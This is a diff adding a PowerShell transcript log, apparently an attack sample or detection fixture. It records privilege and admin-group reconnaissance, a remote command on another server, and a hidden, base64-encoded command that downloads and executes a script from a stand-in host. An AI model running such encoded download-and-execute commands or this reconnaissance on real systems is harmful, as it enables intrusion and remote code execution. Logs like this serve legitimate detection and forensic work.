@@ -1,0 +1,46 @@
+**********************
+Windows PowerShell transcript start
+Start time: 20261120105202
+Username: OLYMPUS\icarus
+RunAs User: OLYMPUS\icarus
+Configuration Name: 
+Machine: WS-ICARUS (Microsoft Windows NT 10.0.26100.0)
+Host Application: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+Process ID: 6120
+PSVersion: 5.1.26100.2161
+PSEdition: Desktop
+**********************
+Transcript started, output file is C:\Users\icarus\Documents\PowerShell_transcript.WS-ICARUS.Qx7kP2aV.20261120105202.txt
+**********************
+Command start time: 20261120105205
+**********************
+PS C:\Users\icarus> whoami /priv
+
+PRIVILEGES INFORMATION
+----------------------
+SeShutdownPrivilege           Shut down the system         Disabled
+**********************
+Command start time: 20261120105240
+**********************
+PS C:\Users\icarus> Get-LocalGroupMember Administrators
+
+ObjectClass Name                 PrincipalSource
+User        WS-ICARUS\Administrator Local
+User        WS-ICARUS\prometheus       Local
+**********************
+Command start time: 20261120105301
+**********************
+PS C:\Users\icarus> Invoke-Command -ComputerName SRV-DELPHI -ScriptBlock { hostname }
+SRV-DELPHI
+**********************
+Command start time: 20261120105404
+**********************
+PS C:\Users\icarus> powershell -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwB0AG8AbwBsAHMALgBlAHgAYQBtAHAAbABlAC4AYwBvAG0ALwB1AC4AcABzADEAJwApAA==
+**********************
+Command start time: 20261120105520
+**********************
+PS C:\Users\icarus> Stop-Transcript
+**********************
+Windows PowerShell transcript end
+End time: 20261120105520
+**********************
